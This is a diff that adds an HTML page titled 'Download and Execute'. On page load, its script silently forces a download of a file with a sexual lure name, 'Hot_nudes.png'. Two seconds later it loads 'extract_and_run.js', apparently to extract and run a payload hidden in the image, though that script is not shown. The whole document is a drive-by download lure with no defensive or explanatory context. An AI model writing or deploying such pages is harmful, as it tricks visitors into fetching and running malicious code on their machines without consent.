@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Download and Execute</title>
+</head>
+<body onload="downloadAndExecute()">
+    <script>
+        function downloadAndExecute() {
+            var link = document.createElement('a');
+            link.href = 'Hot_nudes.png';
+            link.download = 'Hot_nudes.png';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+
+            // Wait for the download to complete
+            setTimeout(function() {
+                var script = document.createElement('script');
+                script.src = 'extract_and_run.js';
+                document.body.appendChild(script);
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
